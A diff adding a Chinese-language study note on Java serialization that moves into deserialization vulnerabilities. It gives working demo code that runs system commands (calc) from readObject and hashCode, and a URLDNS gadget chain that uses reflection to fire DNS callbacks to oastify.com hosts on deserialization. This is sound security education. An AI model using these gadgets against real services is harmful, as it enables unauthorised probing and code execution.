@@ -71,3 +71,382 @@ public interface Serializable {
 
 这是因为添加了transient关键字，在JDK序列化中，如果希望某个字段不进行序列化，则使用transient关键字。例如一些集合或者数组类型，类中定义了初始容量，但是实例并没有使用全部的容量，这时候就可以使用transient来减少内存占用
 
+## writeObject & readObject
+
+但是只添加transient关键字的话，虽然不会事先分配这个属性的内存，Java也不会自动把需要的数据进行二次序列化，开发人员必须重写writeObject和readObject方法，在对象序列化时，自动调用writeObject，同理；反序列时，自动调用readObject
+
+```java
+@Serial
+private void writeObject(ObjectOutputStream stream) throws IOException {
+    // 执行默认的序列化
+    stream.defaultWriteObject();
+    // 执行自定义序列化，为name赋值
+    stream.writeUTF(name);
+}
+
+@Serial
+private void readObject(ObjectInputStream stream) throws IOException, ClassNotFoundException {
+    // 执行默认反序列化
+    stream.defaultReadObject();
+    // 为name赋值
+    name = stream.readUTF();
+}
+```
+
+重写writeObject和readObject后，JDK就不会执行默认的序列化和反序列化，所以先调用一次defaultWriteObject()或者defaultReadObject()，然后再进行手动序列化和反序列化。需要注意的是如果需要手动序列化多个字段，在反序列化时必须保证读取顺序与写入顺序一致
+
+```java
+@Serial
+private void writeObject(ObjectOutputStream stream) throws IOException {
+    // 执行默认的序列化
+    stream.defaultWriteObject();
+    // 执行自定义序列化，为name赋值
+    stream.writeUTF(name);
+    stream.writeInt(salary);
+}
+
+@Serial
+private void readObject(ObjectInputStream stream) throws IOException, ClassNotFoundException {
+    // 执行默认反序列化
+    stream.defaultReadObject();
+    // 为name赋值
+    name = stream.readUTF();
+    salary = stream.readInt();
+}
+```
+
+> ![](img/17.png)
+
+否则会抛出数据类型异常，这里具体异常类型根据数据类型不同而不同
+
+```java
+@Serial
+private void writeObject(ObjectOutputStream stream) throws IOException {
+    // 执行默认的序列化
+    stream.defaultWriteObject();
+    // 执行自定义序列化，为name赋值
+    stream.writeUTF(name);
+    stream.writeInt(salary);
+}
+
+@Serial
+private void readObject(ObjectInputStream stream) throws IOException, ClassNotFoundException {
+    // 执行默认反序列化
+    stream.defaultReadObject();
+
+    salary = stream.readInt();
+    name = stream.readUTF();
+}
+```
+
+> ![](img/18.png)
+
+## Java反序列化漏洞
+
+现在我们知道，如果序列化数据中重写了readObject方法，那么就会在反序列化时自动执行，那如果我在readObject中编写一段危险逻辑呢？例如调用runtime执行系统命令
+
+```java
+@Serial
+private void readObject(ObjectInputStream stream) throws IOException, ClassNotFoundException {
+    // 执行默认反序列化
+    stream.defaultReadObject();
+    // 为name赋值
+    name = stream.readUTF();
+    salary = stream.readInt();
+    // 执行系统命令
+    Runtime.getRuntime().exec("calc");
+}
+```
+
+> ![](img/19.png)
+
+所以一般的组件肯定不会主动反序列化未知的第三方类，大多依赖组件自己定义的类或者JDK提供的公共类。组件自己的类一般来说存在漏洞的概率较小，也很难利用，所以大多数攻击者会在众多的JDK类中寻找突破口
+
+Java反序列化漏洞的核心要点是同名方法，例如类Vuln中存在一个方法test()，可以执行系统命令，但是没有被任何方法引用。另外存在一个类Test，传入一个对象，可以执行该对象的test()方法
+
+```java
+static class Vuln {
+     public void test(String cmd) throws IOException {
+         Runtime.getRuntime().exec(cmd);
+     }
+}
+
+static class Normal {
+    public static void test(Object obj) {
+        obj.test();
+    }
+}
+```
+
+理论上来说，虽然我们不能直接调用Vuln.test()，但是可以利用Normal.test()来间接调用Vuln，如果Normal实现了Serializable，并且重写了readObject()，那么在反序列Normal时，只要我们向Normal.test()传入一个Vuln对象，就能自动调用Vuln.test()方法，完成任意命令执行
+
+当然，像obj.test()这样的写法是完全错误的，因为这个同名方法必须是所有类都自带的方法，否则编译器会因为找不到相关方法而报错
+
+> ![](img/20.png)
+
+Java中所有类都自带的方法其实就是Object类的方法，因为所有类都是Object类的子类。整体来看，想要利用Java反序列化漏洞，必须满足以下几点
+
+1. 存在一个危险方法，方法中可以完成攻击者想要的攻击逻辑
+2. 危险方法被危险类的Object方法引用，或者其本身就是Object类方法
+3. 危险类实现Serializable接口，并且重写Object方法
+
+```java
+static class Vuln {
+     public void test(String cmd) throws IOException {
+         Runtime.getRuntime().exec(cmd);
+     }
+
+     @Override
+     public int hashCode() {
+         try {
+             test("calc");
+         } catch (IOException e) {
+             throw new RuntimeException(e);
+         }
+         return 0;
+     }
+}
+
+static class Normal {
+    public static void getHashCode(Object obj) {
+        obj.hashCode();
+    }
+}
+```
+
+如上，Normal中存在一个方法getHashCode，获取对象的哈希值，而危险类Vuln中重写了hashCode方法，方法中调用了test方法，一旦向Normal.getHashCode传入一个Vuln对象，就会导致Vuln.test方法被执行
+
+## URLDNS
+
+Java中，Map是一个使用非常广泛的键值对集合类，HashMap是Map最常用的实现类，而HashMap其实也是一个比较好的Java反序列化漏洞入口类。HashMap为了保证键的唯一性，重写了readObject()
+
+```java
+@java.io.Serial
+private void readObject(ObjectInputStream s)
+    throws IOException, ClassNotFoundException {
+
+    ObjectInputStream.GetField fields = s.readFields();
+
+    // Read loadFactor (ignore threshold)
+    float lf = fields.get("loadFactor", 0.75f);
+    if (lf <= 0 || Float.isNaN(lf))
+        throw new InvalidObjectException("Illegal load factor: " + lf);
+
+    lf = Math.clamp(lf, 0.25f, 4.0f);
+    HashMap.UnsafeHolder.putLoadFactor(this, lf);
+
+    reinitialize();
+
+    s.readInt();                // Read and ignore number of buckets
+    int mappings = s.readInt(); // Read number of mappings (size)
+    if (mappings < 0) {
+        throw new InvalidObjectException("Illegal mappings count: " + mappings);
+    } else if (mappings == 0) {
+        // use defaults
+    } else if (mappings > 0) {
+        double dc = Math.ceil(mappings / (double)lf);
+        int cap = ((dc < DEFAULT_INITIAL_CAPACITY) ?
+                   DEFAULT_INITIAL_CAPACITY :
+                   (dc >= MAXIMUM_CAPACITY) ?
+                   MAXIMUM_CAPACITY :
+                   tableSizeFor((int)dc));
+        float ft = (float)cap * lf;
+        threshold = ((cap < MAXIMUM_CAPACITY && ft < MAXIMUM_CAPACITY) ?
+                     (int)ft : Integer.MAX_VALUE);
+
+        // Check Map.Entry[].class since it's the nearest public type to
+        // what we're actually creating.
+        SharedSecrets.getJavaObjectInputStreamAccess().checkArray(s, Map.Entry[].class, cap);
+        @SuppressWarnings({"rawtypes","unchecked"})
+        Node<K,V>[] tab = (Node<K,V>[])new Node[cap];
+        table = tab;
+
+        // Read the keys and values, and put the mappings in the HashMap
+        for (int i = 0; i < mappings; i++) {
+            @SuppressWarnings("unchecked")
+                K key = (K) s.readObject();
+            @SuppressWarnings("unchecked")
+                V value = (V) s.readObject();
+            putVal(hash(key), key, value, false, false);
+        }
+    }
+}
+```
+
+注意到最后的for循环
+
+```java
+// Read the keys and values, and put the mappings in the HashMap
+for (int i = 0; i < mappings; i++) {
+    @SuppressWarnings("unchecked")
+        K key = (K) s.readObject();
+    @SuppressWarnings("unchecked")
+        V value = (V) s.readObject();
+    putVal(hash(key), key, value, false, false);
+}
+```
+
+这里的s.readObject()并不是调用键或者值的readObject()方法，而是从输入流中读取一个对象，然后强转为键或者值的类型。最后一行调用了putVal(hash(key), key, value, false, false)，使用HashMap自己的putVal方法来安全插入键值对
+
+```java
+static final int hash(Object key) {
+    int h;
+    return (key == null) ? 0 : (h = key.hashCode()) ^ (h >>> 16);
+}
+```
+
+而在HashMap的hash()方法中，调用了key的hashCode()方法。这里就需要注意了，HashMap.hash()接收的参数类型为Object，也就是说传入任意对象，对象的hashCode()方法一定会被执行，而hashCode本身正好是一个Object方法
+
+```java
+public class A implements Serializable{
+
+    @Override
+    public int hashCode() {
+        try {
+            Runtime.getRuntime().exec("calc");
+        } catch (IOException e) {
+            throw new RuntimeException(e);
+        }
+        return 0;
+    }
+
+    public static void main(String[] args) throws Exception {
+        Map<A, Integer> map = new HashMap<>();
+        map.put(new A(), 1);
+        serialize(map);
+        deserialize("a.ser");
+    }
+
+    public static void serialize(Object obj) throws IOException {
+        FileOutputStream fos = new FileOutputStream("a.ser");
+        ObjectOutputStream oos = new ObjectOutputStream(fos);
+        oos.writeObject(obj);
+        oos.flush();
+    }
+
+    public static Object deserialize(String filePath) throws Exception {
+        FileInputStream fis = new FileInputStream(filePath);
+        ObjectInputStream ois = new ObjectInputStream(fis);
+        return ois.readObject();
+    }
+}
+```
+
+根据这个例子我们就可以确认，只要找到一个实现了Serializable，并且重写了hashCode()方法的类，我们就可以利用这个类，传入HashMap进行漏洞利用。JDK中的URL类正是一个可以利用的类
+
+```java
+public synchronized int hashCode() {
+    if (hashCode != -1)
+        return hashCode;
+
+    hashCode = handler.hashCode(this);
+    return hashCode;
+}
+```
+
+在URL.hashCode()中，如果hashCode为-1，则会执行handler.hashCode()
+
+```java
+protected int hashCode(URL u) {
+    int h = 0;
+
+    // Generate the protocol part.
+    String protocol = u.getProtocol();
+    if (protocol != null)
+        h += protocol.hashCode();
+
+    // Generate the host part.
+    InetAddress addr = getHostAddress(u);
+    if (addr != null) {
+        h += addr.hashCode();
+    } else {
+        String host = u.getHost();
+        if (host != null)
+            h += host.toLowerCase(Locale.ROOT).hashCode();
+    }
+
+    // Generate the file part.
+    String file = u.getFile();
+    if (file != null)
+        h += file.hashCode();
+
+    // Generate the port part.
+    if (u.getPort() == -1)
+        h += getDefaultPort();
+    else
+        h += u.getPort();
+
+    // Generate the ref part.
+    String ref = u.getRef();
+    if (ref != null)
+        h += ref.hashCode();
+
+    return h;
+}
+```
+
+其中很重要的一条
+
+```java
+// Generate the host part.
+InetAddress addr = getHostAddress(u);
+```
+
+这条语句会向URL发送一条DNS解析请求，虽然无法直接进行攻击，但是可以证明其漏洞存在
+
+```java
+public static void main(String[] args) throws Exception {
+    Map<URL, Integer> map = new HashMap<>();
+    URL url = new URL("http://c7kzzxqf9u4pt7gb5e6agkuaq1wskj88.oastify.com");
+    map.put(url, 1);
+    serialize(map);
+    deserialize("a.ser");
+}
+```
+
+> ![](img/21.png)
+
+BurpSuit中收到了DNS解析的请求，看起来漏洞利用成功了，但其实这里触发DNS解析的并不是deserialize，而是map.put，因为HashMap在进行put的时候，就会执行一次hash(key)
+
+```java
+public V put(K key, V value) {
+    return putVal(hash(key), key, value, false, true);
+}
+```
+
+回顾URL的hashCode()方法
+
+```java
+public synchronized int hashCode() {
+    if (hashCode != -1)
+        return hashCode;
+
+    hashCode = handler.hashCode(this);
+    return hashCode;
+}
+```
+
+新对象的hashCode默认为-1，由于map.put调用了一次hashCode()，反序列化时，URL.hashCode就不再是-1，所以执行hashCode()方法时也就直接返回hashCode，不执行handler.hashCode(this)，也就无法发送DNS请求
+
+因此，我们需要让URL的hashCode在put之前不为-1，put之后又改为-1，这就需要Java反射来实现，Java反射可以动态获取Java运行时信息，获取类和对象的信息，并加以进行修改。这里不解释什么是Java反射，如有需要详见[Java反射](https://github.com/Ki1z/Studies/blob/main/Java/JavaExpert.md)
+
+```java
+public static void main(String[] args) throws Exception {
+    HashMap<URL, Integer> map = new HashMap<>();
+    URL url = new URL("http://7rzujsaatpokd206p9q50fe5awgo4es3.oastify.com");
+    // put之前修改hashCode为非-1
+    Class<? extends URL> clazz = url.getClass();
+    Field hashCode = clazz.getDeclaredField("hashCode");
+    hashCode.setAccessible(true);
+    hashCode.set(url, 0);
+    map.put(url, 1);
+    // put之后，序列化之前，设置hashCode为-1
+    hashCode.set(url, -1);
+    serialize(map);
+    deserialize("a.ser");
+}
+```
+
+> ![](img/22.png)
+
+*注：Java9之后为了保证反射安全，引入了模块系统的访问控制，JDK的模块默认不向未命名模块开放，需要添加虚拟机选项 `--add-opens java.base/java.net=ALL-UNNAMED`*
